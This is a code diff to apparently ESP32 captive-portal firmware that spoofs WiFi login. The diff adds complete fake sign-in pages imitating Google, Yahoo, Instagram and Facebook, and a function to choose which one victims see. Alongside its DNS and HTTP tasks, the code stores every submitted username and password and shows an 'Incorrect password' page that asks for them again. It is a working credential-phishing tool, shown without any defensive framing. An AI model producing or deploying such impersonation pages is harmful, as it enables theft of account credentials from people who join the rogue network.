@@ -29,32 +29,198 @@ static const char s_login_page[] =
     "<input name=pass type=password placeholder='Password'>"
     "<button type=submit>Connect</button></form></div></body></html>";
 
-static const char s_fail_page[] =
-    "<!doctype html><html><head><meta name=viewport content='width=device-width,initial-scale=1'>"
-    "<title>WiFi Login</title><style>"
-    "body{font-family:sans-serif;background:#eef2f7;margin:0;padding:24px}"
-    ".card{max-width:380px;margin:40px auto;background:#fff;border-radius:12px;padding:24px;"
-    "box-shadow:0 4px 18px rgba(0,0,0,.15)}h2{margin:0 0 12px;color:#b91c1c}"
-    "p{color:#475569}input{width:100%;padding:12px;margin:8px 0;border:1px solid #cbd5e1;"
-    "border-radius:8px;box-sizing:border-box;font-size:15px}"
-    "button{width:100%;padding:12px;background:#2563eb;color:#fff;border:0;border-radius:8px;"
-    "font-size:16px;margin-top:8px}"
-    "</style></head><body><div class=card><h2>Incorrect password</h2>"
-    "<p>Please try again.</p>"
+static const char s_google_page[] =
+    "<!doctype html><html><head><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Sign in - Google Accounts</title><style>"
+    "body{font-family:Arial,Roboto,sans-serif;background:#fff;color:#202124;margin:0;"
+    "display:flex;justify-content:center;align-items:center;min-height:100vh}"
+    ".card{width:380px;max-width:94vw;border:1px solid #dadce0;border-radius:8px;"
+    "padding:38px 32px;text-align:center;box-sizing:border-box}"
+    ".logo{font-size:38px;font-weight:700;letter-spacing:-2px;margin-bottom:8px}"
+    ".logo span:nth-child(1){color:#4285f4}.logo span:nth-child(2){color:#ea4335}"
+    ".logo span:nth-child(3){color:#fbbc05}.logo span:nth-child(4){color:#4285f4}"
+    ".logo span:nth-child(5){color:#34a853}.logo span:nth-child(6){color:#ea4335}"
+    "h1{font-weight:400;font-size:24px;margin:8px 0 4px}"
+    "p.sub{color:#5f6368;font-size:15px;margin:0 0 24px}"
+    "input{width:100%;padding:13px 14px;margin:6px 0;border:1px solid #dadce0;"
+    "border-radius:4px;font-size:15px;box-sizing:border-box}"
+    "input:focus{outline:2px solid #1a73e8;border-color:transparent}"
+    "button{width:100%;padding:11px;margin-top:18px;background:#1a73e8;color:#fff;border:0;"
+    "border-radius:4px;font-size:15px;font-weight:500;cursor:pointer}"
+    ".row{display:flex;justify-content:space-between;font-size:13px;margin-top:18px}"
+    ".row a{color:#1a73e8;text-decoration:none}"
+    "</style></head><body><div class=card>"
+    "<div class=logo><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div>"
+    "<h1>Sign in</h1><p class=sub>Use your Google Account</p>"
     "<form method=POST action=/login>"
-    "<input name=user placeholder='Username or email' autocomplete=off>"
+    "<input name=user placeholder='Email or phone' autocomplete=username required>"
+    "<input name=pass type=password placeholder='Enter your password' autocomplete=current-password required>"
+    "<button type=submit>Next</button></form>"
+    "<div class=row><a href='#'>Forgot email?</a><a href='#'>Create account</a></div>"
+    "</div></body></html>";
+
+static const char s_yahoo_page[] =
+    "<!doctype html><html><head><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Sign in to Yahoo</title><style>"
+    "body{font-family:Arial,Helvetica,sans-serif;background:#f5f6fa;color:#232a31;margin:0;"
+    "display:flex;justify-content:center;align-items:center;min-height:100vh}"
+    ".card{width:360px;max-width:94vw;background:#fff;border-radius:8px;padding:34px 30px;"
+    "box-shadow:0 2px 16px rgba(0,0,0,.12);box-sizing:border-box;text-align:center}"
+    ".logo{font-size:40px;font-weight:800;letter-spacing:-2px;color:#6001d2;margin-bottom:8px}"
+    ".logo span{color:#ff0051}"
+    "h1{font-size:22px;font-weight:600;margin:6px 0 22px}"
+    "input{width:100%;padding:13px 12px;margin:7px 0;border:1px solid #b9c1c9;"
+    "border-radius:5px;font-size:15px;box-sizing:border-box}"
+    "button{width:100%;padding:12px;margin-top:16px;background:#6001d2;color:#fff;border:0;"
+    "border-radius:24px;font-size:16px;font-weight:700;cursor:pointer}"
+    ".links{font-size:13px;margin-top:18px}.links a{color:#6001d2;text-decoration:none;display:block;margin:7px 0}"
+    "</style></head><body><div class=card>"
+    "<div class=logo>yahoo<span>!</span></div><h1>Sign in to Yahoo</h1>"
+    "<form method=POST action=/login>"
+    "<input name=user placeholder='Username, email or mobile' autocomplete=username required>"
+    "<input name=pass type=password placeholder='Password' autocomplete=current-password required>"
+    "<button type=submit>Next</button></form>"
+    "<div class=links><a href='#'>Forgot username?</a><a href='#'>Create an account</a></div>"
+    "</div></body></html>";
+
+static const char s_instagram_page[] =
+    "<!doctype html><html><head><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Instagram</title><style>"
+    "body{font-family:Arial,Helvetica,sans-serif;background:#fafafa;color:#262626;margin:0;"
+    "min-height:100vh;display:flex;align-items:center;justify-content:center}"
+    ".wrap{width:350px;max-width:94vw}"
+    ".card{background:#fff;border:1px solid #dbdbdb;border-radius:4px;padding:34px 34px 22px;"
+    "text-align:center;box-sizing:border-box}"
+    ".logo{font-family:'Brush Script MT','Segoe Script',cursive;font-size:42px;font-weight:700;"
+    "background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);"
+    "-webkit-background-clip:text;background-clip:text;color:transparent;margin-bottom:16px}"
+    "input{width:100%;padding:11px 10px;margin:5px 0;border:1px solid #dbdbdb;"
+    "border-radius:4px;background:#fafafa;font-size:13px;box-sizing:border-box}"
+    "button{width:100%;padding:9px;margin-top:12px;background:#0095f6;color:#fff;border:0;"
+    "border-radius:8px;font-size:14px;font-weight:700;cursor:pointer}"
+    ".or{display:flex;align-items:center;color:#8e8e8e;font-size:12px;margin:18px 0 12px}"
+    ".or:before,.or:after{content:'';flex:1;height:1px;background:#dbdbdb;margin:0 16px}"
+    ".fb{color:#385185;font-size:14px;font-weight:700;text-decoration:none;display:block}"
+    ".forgot{color:#00376b;font-size:12px;text-decoration:none;display:block;margin-top:18px}"
+    ".signup{background:#fff;border:1px solid #dbdbdb;border-radius:4px;margin-top:12px;"
+    "padding:20px;text-align:center;font-size:14px}"
+    ".signup a{color:#0095f6;font-weight:700;text-decoration:none}"
+    "</style></head><body><div class=wrap><div class=card>"
+    "<div class=logo>Instagram</div>"
+    "<form method=POST action=/login>"
+    "<input name=user placeholder='Phone number, username, or email' autocomplete=username required>"
+    "<input name=pass type=password placeholder='Password' autocomplete=current-password required>"
+    "<button type=submit>Log in</button></form>"
+    "<div class=or>OR</div><a class=fb href='#'>Log in with Facebook</a>"
+    "<a class=forgot href='#'>Forgot password?</a></div>"
+    "<div class=signup>Don't have an account? <a href='#'>Sign up</a></div>"
+    "</div></body></html>";
+
+static const char s_facebook_page[] =
+    "<!doctype html><html><head><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Log into Facebook</title><style>"
+    "body{font-family:Helvetica,Arial,sans-serif;background:#f0f2f5;color:#1c1e21;margin:0;"
+    "min-height:100vh}"
+    ".top{background:#fff;border-bottom:1px solid #dddfe2;padding:16px 0;text-align:center}"
+    ".top .logo{color:#1877f2;font-size:34px;font-weight:800;letter-spacing:-1px;"
+    "font-family:Helvetica,Arial,sans-serif}"
+    ".wrap{display:flex;justify-content:center;padding:34px 16px}"
+    ".card{width:396px;max-width:100%;background:#fff;border-radius:8px;padding:28px 28px 24px;"
+    "box-shadow:0 2px 4px rgba(0,0,0,.1),0 8px 16px rgba(0,0,0,.1);box-sizing:border-box;text-align:center}"
+    "h1{font-size:22px;font-weight:700;margin:0 0 14px}"
+    "input{width:100%;padding:13px 14px;margin:6px 0;border:1px solid #dddfe2;"
+    "border-radius:6px;font-size:15px;box-sizing:border-box}"
+    "input:focus{outline:2px solid #1877f2;border-color:transparent}"
+    ".login{width:100%;padding:12px;margin-top:8px;background:#1877f2;color:#fff;border:0;"
+    "border-radius:6px;font-size:17px;font-weight:700;cursor:pointer}"
+    ".forgot{display:block;color:#1877f2;font-size:14px;text-decoration:none;margin:14px 0 18px}"
+    ".line{height:1px;background:#dadde1;margin:0 0 18px}"
+    ".new{display:inline-block;padding:12px 26px;background:#42b72a;color:#fff;"
+    "border-radius:6px;font-size:16px;font-weight:700;text-decoration:none}"
+    "</style></head><body>"
+    "<div class=top><div class=logo>facebook</div></div>"
+    "<div class=wrap><div class=card><h1>Log into Facebook</h1>"
+    "<form method=POST action=/login>"
+    "<input name=user placeholder='Email or mobile number' autocomplete=username required>"
+    "<input name=pass type=password placeholder='Password' autocomplete=current-password required>"
+    "<button class=login type=submit>Log In</button></form>"
+    "<a class=forgot href='#'>Forgot password?</a><div class=line></div>"
+    "<a class=new href='#'>Create new account</a></div></div></body></html>";
+
+static const char s_fail_page[] =
+    "<!doctype html><html><head><meta charset=utf-8>"
+    "<meta name=viewport content='width=device-width,initial-scale=1'>"
+    "<title>Incorrect password</title><style>"
+    "body{font-family:Arial,sans-serif;background:#f5f6fa;color:#202124;margin:0;"
+    "display:flex;justify-content:center;align-items:center;min-height:100vh}"
+    ".card{width:360px;max-width:94vw;background:#fff;border-radius:10px;padding:30px;"
+    "box-shadow:0 4px 18px rgba(0,0,0,.12);box-sizing:border-box;text-align:center}"
+    "h1{font-size:22px;margin:0 0 8px;color:#c5221f}p{color:#5f6368;margin:0 0 20px}"
+    "input{width:100%;padding:12px;margin:6px 0;border:1px solid #cbd5e1;"
+    "border-radius:6px;font-size:15px;box-sizing:border-box}"
+    "button{width:100%;padding:11px;margin-top:12px;background:#1a73e8;color:#fff;border:0;"
+    "border-radius:6px;font-size:15px;font-weight:600;cursor:pointer}"
+    "</style></head><body><div class=card>"
+    "<h1>Incorrect password</h1><p>The password you entered is incorrect. Please try again.</p>"
+    "<form method=POST action=/login>"
+    "<input name=user placeholder='Email or phone' autocomplete=off>"
     "<input name=pass type=password placeholder='Password'>"
-    "<button type=submit>Connect</button></form></div></body></html>";
+    "<button type=submit>Try again</button></form></div></body></html>";
 
 static volatile bool s_running;
 static volatile bool s_dns_up;
 static volatile bool s_http_up;
+static volatile int s_site = PORTAL_SITE_GENERIC;
 static TaskHandle_t s_dns_task;
 static TaskHandle_t s_http_task;
 static portMUX_TYPE s_mux = portMUX_INITIALIZER_UNLOCKED;
 static char s_user[33];
 static char s_pass[33];
 static volatile int s_cred_count;
+
+static const char *login_page_for(int site)
+{
+    switch (site) {
+    case PORTAL_SITE_GOOGLE:
+        return s_google_page;
+    case PORTAL_SITE_YAHOO:
+        return s_yahoo_page;
+    case PORTAL_SITE_INSTAGRAM:
+        return s_instagram_page;
+    case PORTAL_SITE_FACEBOOK:
+        return s_facebook_page;
+    default:
+        return s_login_page;
+    }
+}
+
+void portal_set_site(int site)
+{
+    if (site < 0 || site >= PORTAL_SITE_COUNT) {
+        site = PORTAL_SITE_GENERIC;
+    }
+    s_site = site;
+}
+
+const char *portal_site_name(int site)
+{
+    switch (site) {
+    case PORTAL_SITE_GOOGLE:
+        return "Google";
+    case PORTAL_SITE_YAHOO:
+        return "Yahoo";
+    case PORTAL_SITE_INSTAGRAM:
+        return "Instagram";
+    case PORTAL_SITE_FACEBOOK:
+        return "Facebook";
+    default:
+        return "WiFi";
+    }
+}
 
 static void store_cred(const char *user, const char *pass)
 {
@@ -106,6 +272,9 @@ static void dns_task(void *arg)
         vTaskDelete(NULL);
         return;
     }
+
+    int opt = 1;
+    setsockopt(sock, SOL_SOCKET, SO_REUSEADDR, &opt, sizeof(opt));
 
     struct sockaddr_in addr;
     memset(&addr, 0, sizeof(addr));
@@ -329,7 +498,7 @@ static void handle_client(int fd)
         }
         send_page(fd, s_fail_page);
     } else {
-        send_page(fd, s_login_page);
+        send_page(fd, login_page_for(s_site));
     }
 }
 
